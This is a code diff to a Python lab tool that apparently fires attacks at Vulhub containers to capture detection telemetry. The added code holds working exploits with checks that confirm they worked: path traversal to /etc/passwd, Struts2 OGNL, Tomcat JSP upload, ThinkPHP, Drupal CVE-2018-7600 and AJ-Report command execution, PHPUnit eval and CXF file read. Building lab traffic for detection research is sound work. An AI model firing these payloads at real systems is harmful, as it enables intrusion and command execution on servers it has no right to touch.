@@ -520,7 +520,7 @@ def _restart_plan(restart: ComposeRestart) -> dict[str, Any]:
 
 
 def _dry_run_plan(target_id: str, index: str, benign_requests: int) -> dict[str, Any]:
-    target, _path, kind = _target_details(target_id)
+    target, path, kind = _target_details(target_id)
     host = str((target or {}).get("host", lab_targets.LAB_VULHUB_HOST))
     port = (target or {}).get("port")
     sourcetypes = (
@@ -556,7 +556,7 @@ def _dry_run_plan(target_id: str, index: str, benign_requests: int) -> dict[str,
             ),
             "probes": {
                 "benign": _probe_name(_benign_handler(kind), "http_get"),
-                "attack": _probe_name(_attack_handler(kind), "web_attack_probe"),
+                "attack": _probe_name(_attack_handler(kind, path), "web_attack_probe"),
             },
         }
         if profile.env_keys:
@@ -585,9 +585,9 @@ def _validate_request(index: str, benign_requests: int) -> None:
         raise ValueError("benign request count must be non-negative")
 
 
-def _http_request(
+def _http_exchange(
     method: str, url: str, headers: dict[str, str], content: str | None = None
-) -> int:
+) -> tuple[int, dict[str, str], str]:
     response = httpx.request(
         method,
         url,
@@ -597,7 +597,15 @@ def _http_request(
         follow_redirects=False,
         verify=False,
     )
-    return int(response.status_code)
+    response_headers = {name.lower(): value for name, value in response.headers.items()}
+    return int(response.status_code), response_headers, response.text[:4096]
+
+
+def _http_request(
+    method: str, url: str, headers: dict[str, str], content: str | None = None
+) -> int:
+    status, _headers, _body = _http_exchange(method, url, headers, content)
+    return status
 
 
 def _redis_command(host: str, port: int, *parts: str, client_name: str | None = None) -> None:
@@ -681,18 +689,35 @@ def _send_web_attack_probe(kind: str, host: str, port: int) -> tuple[int, dict[s
     headers = {"X-Forwarded-For": ATTACKER_IP}
     base_url = f"http://{host}:{port}"
     if kind == "httpd":
-        path = "/cgi-bin/.%2e/.%2e/.%2e/etc/passwd"
-        status = _http_request("GET", f"{base_url}{path}", headers)
-        return 1, {"headers": headers, "method": "GET", "path": path, "http_status": status}
+        path = "/icons/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd"
+        status, _response_headers, body = _http_exchange("GET", f"{base_url}{path}", headers)
+        return 1, {
+            "headers": headers,
+            "method": "GET",
+            "path": path,
+            "http_status": status,
+            "exploit": True,
+            "effect": "passwd_disclosure",
+            "effect_verified": "root:" in body,
+            "response_excerpt": body[:1024],
+        }
     if kind == "struts2":
-        headers["Content-Type"] = "%{7*7}"
-        status = _http_request("POST", f"{base_url}/", headers, "")
+        headers["Content-Type"] = (
+            "%{#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse']"
+            ".addHeader('vulhub',233*233)}.multipart/form-data"
+        )
+        status, response_headers, _body = _http_exchange("POST", f"{base_url}/", headers, "")
+        evaluated = response_headers.get("vulhub")
         return 1, {
             "headers": headers,
             "method": "POST",
             "path": "/",
             "body": "",
             "http_status": status,
+            "exploit": True,
+            "effect": "ognl_content_type_evaluation",
+            "effect_verified": evaluated == "54289",
+            "response_header_vulhub": evaluated,
         }
     if kind == "spring":
         path = "/"
@@ -705,6 +730,9 @@ def _send_web_attack_probe(kind: str, host: str, port: int) -> tuple[int, dict[s
             "path": path,
             "body": body,
             "http_status": status,
+            "exploit": True,
+            "effect": "access_log_pattern_write",
+            "effect_verified": False,
         }
     if kind == "elasticsearch":
         path = "/_search"
@@ -717,12 +745,15 @@ def _send_web_attack_probe(kind: str, host: str, port: int) -> tuple[int, dict[s
             "path": path,
             "body": body,
             "http_status": status,
+            "exploit": True,
+            "effect": "dynamic_script_evaluation",
+            "effect_verified": False,
         }
     raise ValueError(f"no web probe recipe for {kind}")
 
 
-def _send_attack_probe(kind: str, host: str, port: int) -> tuple[int, dict[str, object]]:
-    handler = _attack_handler(kind)
+def _send_attack_probe(kind: str, path: str, host: str, port: int) -> tuple[int, dict[str, object]]:
+    handler = _attack_handler(kind, path)
     return handler(host, port)  # type: ignore[no-any-return]
 
 
@@ -730,6 +761,8 @@ def _send_attack_probe(kind: str, host: str, port: int) -> tuple[int, dict[str, 
 _ATTACK_HANDLERS: dict[str, Any] = {}
 _BENIGN_FALLBACKS: dict[str, Any] = {}
 _ATTACK_FALLBACKS: dict[str, Any] = {}
+# Env-specific exploit probes (Vulhub README PoCs), keyed by lowercase vulhub path.
+_ATTACK_PROBES_BY_PATH: dict[str, Any] = {}
 
 
 def _benign_handler(kind: str) -> Any:
@@ -737,7 +770,10 @@ def _benign_handler(kind: str) -> Any:
     return _BENIGN_HANDLERS.get(kind) or _BENIGN_FALLBACKS.get(kind)
 
 
-def _attack_handler(kind: str) -> Any:
+def _attack_handler(kind: str, path: str = "") -> Any:
+    probe = _ATTACK_PROBES_BY_PATH.get(path.lower())
+    if probe:
+        return probe
     return _ATTACK_HANDLERS.get(kind) or _ATTACK_FALLBACKS.get(kind) or _attack_http_generic
 
 
@@ -767,13 +803,25 @@ def _attack_nginx(host: str, port: int) -> tuple[int, dict[str, object]]:
     headers = {"X-Forwarded-For": ATTACKER_IP}
     headers["Range"] = "bytes=0-0,1-1"
     status = _http_request("GET", f"http://{host}:{port}/", headers)
-    return 1, {"headers": headers, "method": "GET", "path": "/", "http_status": status}
+    return 1, {
+        "headers": headers,
+        "method": "GET",
+        "path": "/",
+        "http_status": status,
+        "exploit": True,
+    }
 
 
 def _attack_solr(host: str, port: int) -> tuple[int, dict[str, object]]:
     headers = {"User-Agent": "${jndi:ldap://127.0.0.1:1/a}"}
     status = _http_request("GET", f"http://{host}:{port}/solr/", headers)
-    return 1, {"headers": headers, "method": "GET", "path": "/solr/", "http_status": status}
+    return 1, {
+        "headers": headers,
+        "method": "GET",
+        "path": "/solr/",
+        "http_status": status,
+        "exploit": True,
+    }
 
 
 def _attack_postgres(host: str, port: int) -> tuple[int, dict[str, object]]:
@@ -782,23 +830,31 @@ def _attack_postgres(host: str, port: int) -> tuple[int, dict[str, object]]:
 
 
 def _attack_tomcat(host: str, port: int) -> tuple[int, dict[str, object]]:
+    put_path = "/probe.jsp/"
     jsp_url = f"http://{host}:{port}/probe.jsp"
-    payload = '<%@ page contentType="text/plain" %>ok'
+    payload = '<%@ page contentType="text/plain" %><%= 7*6 %>ok'
+    attack_headers = {"X-Forwarded-For": ATTACKER_IP}
     count = 0
     probe_failed = False
     statuses: list[int] = []
+    executed_body = ""
     try:
         count += 1
-        statuses.append(_http_request("PUT", jsp_url, {"X-Forwarded-For": ATTACKER_IP}, payload))
+        statuses.append(
+            _http_request("PUT", f"http://{host}:{port}{put_path}", attack_headers, payload)
+        )
         count += 1
-        statuses.append(_http_request("GET", jsp_url, {"X-Forwarded-For": ATTACKER_IP}))
+        get_status, _response_headers, executed_body = _http_exchange(
+            "GET", jsp_url, attack_headers
+        )
+        statuses.append(get_status)
     except BaseException:
         probe_failed = True
         raise
     finally:
         try:
             count += 1
-            status = _http_request("DELETE", jsp_url, {"X-Forwarded-For": ATTACKER_IP})
+            status = _http_request("DELETE", f"http://{host}:{port}{put_path}", attack_headers)
             statuses.append(status)
             if status not in {200, 202, 204, 404}:
                 raise RuntimeError(f"Tomcat probe cleanup failed with HTTP {status}")
@@ -807,10 +863,14 @@ def _attack_tomcat(host: str, port: int) -> tuple[int, dict[str, object]]:
                 raise
     return count, {
         "method_sequence": ["PUT", "GET", "DELETE"],
-        "path": "/probe.jsp",
+        "path": put_path,
         "body": payload,
         "http_status": statuses[1] if len(statuses) > 1 else None,
         "http_statuses": statuses,
+        "exploit": True,
+        "effect": "uploaded_jsp_execution",
+        "effect_verified": "42ok" in executed_body,
+        "response_excerpt": executed_body[:1024],
     }
 
 
@@ -864,27 +924,185 @@ def _attack_telnet(host: str, port: int) -> tuple[int, dict[str, object]]:
     return 1, {"protocol": "telnet login", "target": f"{host}:{port}"}
 
 
+def _attack_thinkphp_5_rce(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    path = (
+        "/index.php?s=/Index/\\think\\app/invokefunction"
+        "&function=call_user_func_array&vars[0]=phpinfo&vars[1][]=-1"
+    )
+    status, _response_headers, body = _http_exchange("GET", f"http://{host}:{port}{path}", headers)
+    return 1, {
+        "headers": headers,
+        "method": "GET",
+        "path": path,
+        "http_status": status,
+        "exploit": True,
+        "effect": "phpinfo_execution",
+        "effect_verified": "phpinfo()" in body,
+        "response_excerpt": body[:1024],
+    }
+
+
+def _attack_drupal_cve_2018_7600(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {
+        "X-Forwarded-For": ATTACKER_IP,
+        "Content-Type": "application/x-www-form-urlencoded",
+    }
+    path = "/user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax"
+    body = (
+        "form_id=user_register_form&_drupal_ajax=1"
+        "&mail[#post_render][]=exec&mail[#type]=markup&mail[#markup]=id"
+    )
+    status, _response_headers, response = _http_exchange(
+        "POST", f"http://{host}:{port}{path}", headers, body
+    )
+    return 1, {
+        "headers": headers,
+        "method": "POST",
+        "path": path,
+        "body": body,
+        "http_status": status,
+        "exploit": True,
+        "effect": "command_execution_id",
+        "effect_verified": "uid=" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_phpunit_cve_2017_9841(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP}
+    path = "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php"
+    body = "<?php echo 'portal5-'.(7*7);"
+    status, _response_headers, response = _http_exchange(
+        "POST", f"http://{host}:{port}{path}", headers, body
+    )
+    return 1, {
+        "headers": headers,
+        "method": "POST",
+        "path": path,
+        "body": body,
+        "http_status": status,
+        "exploit": True,
+        "effect": "php_code_evaluation",
+        "effect_verified": "portal5-49" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_aj_report_cnvd_2024_15077(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {"X-Forwarded-For": ATTACKER_IP, "Content-Type": "application/json;charset=UTF-8"}
+    path = "/dataSetParam/verification;swagger-ui/"
+    rule = (
+        "function verification(data){"
+        'a = new java.lang.ProcessBuilder("id").start().getInputStream();'
+        "r=new java.io.BufferedReader(new java.io.InputStreamReader(a));"
+        "ss='';while((line = r.readLine()) != null){ss+=line};return ss;}"
+    )
+    body = json.dumps(
+        {
+            "ParamName": "",
+            "paramDesc": "",
+            "paramType": "",
+            "sampleItem": "1",
+            "mandatory": True,
+            "requiredFlag": 1,
+            "validationRules": rule,
+        }
+    )
+    status, _response_headers, response = _http_exchange(
+        "POST", f"http://{host}:{port}{path}", headers, body
+    )
+    return 1, {
+        "headers": headers,
+        "method": "POST",
+        "path": path,
+        "body": body,
+        "http_status": status,
+        "exploit": True,
+        "effect": "java_command_execution_id",
+        "effect_verified": "uid=" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
+def _attack_apache_cxf_cve_2024_28752(host: str, port: int) -> tuple[int, dict[str, object]]:
+    headers = {
+        "X-Forwarded-For": ATTACKER_IP,
+        "Content-Type": "multipart/related; boundary=----kkkkkk123123213",
+    }
+    path = "/test"
+    body = (
+        "------kkkkkk123123213\r\n"
+        'Content-Disposition: form-data; name="1"\r\n'
+        "\r\n"
+        '<soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" '
+        'xmlns:web="http://service.namespace/">\r\n'
+        "   <soapenv:Header/>\r\n"
+        "   <soapenv:Body>\r\n"
+        "      <web:test>\r\n"
+        "         <arg0>\r\n"
+        '<count><xop:Include xmlns:xop="http://www.w3.org/2004/08/xop/include" '
+        'href="file:///etc/hosts"></xop:Include></count>\r\n'
+        "</arg0>\r\n"
+        "      </web:test>\r\n"
+        "   </soapenv:Body>\r\n"
+        "</soapenv:Envelope>\r\n"
+        "------kkkkkk123123213--\r\n"
+    )
+    status, _response_headers, response = _http_exchange(
+        "POST", f"http://{host}:{port}{path}", headers, body
+    )
+    return 1, {
+        "headers": headers,
+        "method": "POST",
+        "path": path,
+        "body": body,
+        "http_status": status,
+        "exploit": True,
+        "effect": "ssrf_etc_hosts_read",
+        "effect_verified": "127.0.0.1" in response,
+        "response_excerpt": response[:1024],
+    }
+
+
 def _attack_http_generic(host: str, port: int) -> tuple[int, dict[str, object]]:
     try:
         headers = {"X-Forwarded-For": ATTACKER_IP}
         status = _http_request("GET", f"http://{host}:{port}/", headers)
-        return 1, {"headers": headers, "method": "GET", "path": "/", "http_status": status}
+        return 1, {
+            "headers": headers,
+            "method": "GET",
+            "path": "/",
+            "http_status": status,
+            "probe_kind": "generic_connectivity",
+            "exploit": False,
+        }
     except OSError:
-        return 0, {"error": "HTTP probe failed", "target": f"{host}:{port}"}
+        return 0, {
+            "error": "HTTP probe failed",
+            "target": f"{host}:{port}",
+            "probe_kind": "generic_connectivity",
+            "exploit": False,
+        }
 
 
 def _attack_outcome(attack_count: int, indicators: dict[str, object]) -> dict[str, object]:
-    """Execution ladder from probe-side facts only: executed < attempted < succeeded."""
+    """Execution ladder from probe-side facts only: failed < executed/attempted < succeeded."""
     status = indicators.get("http_status")
-    if isinstance(status, int) and 200 <= status < 400:
+    reached = bool(attack_count) or status is not None
+    exploit = indicators.get("exploit") is not False
+    if not exploit:
+        stage = "executed" if reached else "failed"
+    elif indicators.get("effect_verified"):
         stage = "succeeded"
-    elif status is not None or attack_count:
+    elif reached:
         stage = "attempted"
     else:
-        stage = "executed"
+        stage = "failed"
     outcome: dict[str, object] = {
         "stage": stage,
         "http_status": status if isinstance(status, int) else None,
+        "no_exploit_probe": not exploit,
     }
     if indicators.get("error"):
         outcome["detail"] = str(indicators["error"])[:200]
@@ -892,12 +1110,17 @@ def _attack_outcome(attack_count: int, indicators: dict[str, object]) -> dict[st
 
 
 def _attack_phase(
-    kind: str, host: str, port: int, no_attack: bool
+    kind: str, path: str, host: str, port: int, no_attack: bool
 ) -> tuple[str | None, str | None, int, dict[str, object], dict[str, object]]:
     if no_attack:
-        return None, None, 0, {}, {"stage": "none", "http_status": None}
+        outcome: dict[str, object] = {
+            "stage": "none",
+            "http_status": None,
+            "no_exploit_probe": True,
+        }
+        return None, None, 0, {}, outcome
     attack_start = _utc_timestamp()
-    attack_count, attacker_indicators = _send_attack_probe(kind, host, port)
+    attack_count, attacker_indicators = _send_attack_probe(kind, path, host, port)
     outcome = _attack_outcome(attack_count, attacker_indicators)
     return attack_start, _utc_timestamp(), attack_count, attacker_indicators, outcome
 
@@ -2082,7 +2305,7 @@ def run_capture(
             kind, connect_host, port, target_id, index, benign_requests
         )
         attack_start, attack_end, attack_count, attacker_indicators, attack_outcome = _attack_phase(
-            kind, connect_host, port, no_attack
+            kind, path, connect_host, port, no_attack
         )
         events, flow_receipt = _capture_window_events(
             target_id,
@@ -2232,6 +2455,15 @@ _BENIGN_FALLBACKS.update(
 )
 _ATTACK_FALLBACKS.update(
     {"libssh": _attack_ssh, "openssh": _attack_ssh, "inetutils": _attack_telnet}
+)
+_ATTACK_PROBES_BY_PATH.update(
+    {
+        "thinkphp/5-rce": _attack_thinkphp_5_rce,
+        "drupal/cve-2018-7600": _attack_drupal_cve_2018_7600,
+        "phpunit/cve-2017-9841": _attack_phpunit_cve_2017_9841,
+        "aj-report/cnvd-2024-15077": _attack_aj_report_cnvd_2024_15077,
+        "apache-cxf/cve-2024-28752": _attack_apache_cxf_cve_2024_28752,
+    }
 )
 
 
